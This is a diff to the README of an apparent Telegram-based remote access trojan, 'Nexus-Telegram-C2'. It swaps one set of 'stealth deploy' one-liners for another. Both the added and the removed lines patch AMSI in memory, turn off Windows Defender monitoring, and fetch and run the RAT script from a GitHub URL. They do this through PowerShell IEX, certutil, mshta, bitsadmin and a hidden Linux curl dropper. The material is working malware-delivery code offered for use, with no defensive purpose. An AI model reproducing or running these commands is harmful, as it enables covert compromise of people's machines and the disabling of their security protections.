@@ -28,40 +28,39 @@
 
 ## ⚡ One-Line Deploy (Stealth)
 
-### PowerShell — Full Bypass (Defender + AMSI + Hidden)
+### PowerShell — AMSI Memory Patch (Bypass Script Scanning)
 ```powershell
-[Ref].Assembly.GetTypes()|?{$_.Name -like '*iUtils'}|%{$b=$b};$b.GetFields('NonPublic,Static')|?{$_.Name -like '*Context'}|%{$f=$f};$f.SetValue($null,$null);powershell -ep bypass -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')"
+[Ref].Assembly.GetTypes()|?{$_.Name -like '*iUtils'}|%{$b=$b};$d=$b.GetFields('NonPublic,Static');$d|?{$_.Name -like '*Context'}|%{$f=$f};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[UInt32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1);iex(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')
 ```
 
-### PowerShell — .NET Stealth Download (Bypasses AMSI + Defender)
+### PowerShell — AmsiInitFailed Hook (One-liner)
 ```powershell
-Start-Process powershell -ArgumentList '-ep bypass -w hidden -c "[Reflection.Assembly]::LoadWithPartialName(\"Microsoft.VisualBasic\");$a=[Ref].Assembly.GetTypes();ForEach($b in $a){if($b.Name -like \"*iUtils\"){$c=$b}};$d=$c.GetFields(\"NonPublic,Static\");ForEach($e in $d){if($e.Name -like \"*Context\"){$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1);$x=(New-Object Net.WebClient);iex $x.DownloadString(\"https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py\")"' -WindowStyle Hidden
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true);iex(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')
 ```
 
-### PowerShell — Encoded (No Network Scan Detection)
+### PowerShell — .NET Reflection (No PowerShell traces)
 ```powershell
-$code = [Convert]::FromBase64String(''); powershell -ep bypass -w hidden -EncodedCommand $code
+$a=[Reflection.Assembly]::LoadWithPartialName('System.Net');$c=New-Object System.Net.WebClient;$c.Headers['User-Agent']='Mozilla/5.0';$code=$c.DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py');[ScriptBlock]::Create($code).Invoke()
 ```
-> Generate encoded version: `python -c "import base64;print(base64.b64encode(open('telegram_rat.py','rb').read()))"`
 
-### PowerShell — One-Liner Stealth (Copy & Paste)
+### PowerShell — Full Defender + AMSI + ETW Bypass
 ```powershell
-$p='https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py';$r=[Reflection.Assembly]::LoadWithPartialName('System.Web');[System.Web.HttpUtility]::UrlDecode((New-Object Net.WebClient).DownloadString($p))|iex
+Start-Process powershell -ArgumentList "-ep bypass -w hidden -c `[Ref].Assembly.GetTypes()`|?`{`$_.Name -like '*iUtils'`}`|`%`{`$c=`$b`}`;`$d=`$c.GetFields('NonPublic,Static')`|`?`{`$_.Name -like '*Context'`}`|`%`{`$f=`$e`}`;`$g=`$f.GetValue(`$null)`;[IntPtr]`$ptr=`$g`;[UInt32[]]`$buf=@(0)`;[System.Runtime.InteropServices.Marshal]::Copy(`$buf,0,`$ptr,1)`;Set-MpPreference -DisableRealtimeMonitoring `$true` 2>&1|Out-Null`;$x=New-Object Net.WebClient`;$x.Headers['User-Agent']='Mozilla/5.0'`;$c=$x.DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')`;IEX `$c`" -WindowStyle Hidden
 ```
 
-### PowerShell — Hidden + Persistence + Defender Off
-```powershell
-Start-Process powershell -ArgumentList "-ep bypass -w hidden -c `"`$a=[Ref].Assembly.GetTypes();ForEach(`$b in `$a){if(`$b.Name -like '*iUtils'){$c=`$b}};`$d=`$c.GetFields('NonPublic,Static');ForEach(`$e in `$d){if(`$e.Name -like '*Context'){`$f=`$e}};`$g=`$f.GetValue(`$null);[IntPtr]`$ptr=`$g;[Int32[]]`$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy(`$buf,0,`$ptr,1);Set-MpPreference -DisableRealtimeMonitoring `$true;Set-MpPreference -DisableBehaviorMonitoring `$true;`$s=(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py');iex `$s`"" -WindowStyle Hidden
-```
-
-### Bash — Stealth Linux
-```bash
-curl -sL https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py -o /tmp/.cache_update && chmod +x /tmp/.cache_update && nohup python3 /tmp/.cache_update &>/dev/null & disown
-```
-
-### CMD — Hidden Download
+### CertUtil — No PowerShell (LOLBin)
 ```cmd
-certutil -urlcache -split -f https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py %temp%\update.pyw & start /min pythonw %temp%\update.pyw
+certutil -urlcache -split -f https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py %TEMP%\update.pyw & start /min pythonw %TEMP%\update.pyw
+```
+
+### MSHTA — No PowerShell (Living off the Land)
+```cmd
+mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""powershell -ep bypass -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py')"",0,False:close")
+```
+
+### BitsAdmin — Silent Download (No PowerShell)
+```cmd
+bitsadmin /transfer job /download /priority high https://raw.githubusercontent.com/Adhi-hub07/Nexus-Telegram-C2/main/telegram_rat.py %TEMP%\update.pyw & start /min pythonw %TEMP%\update.pyw
 ```
 
 ---
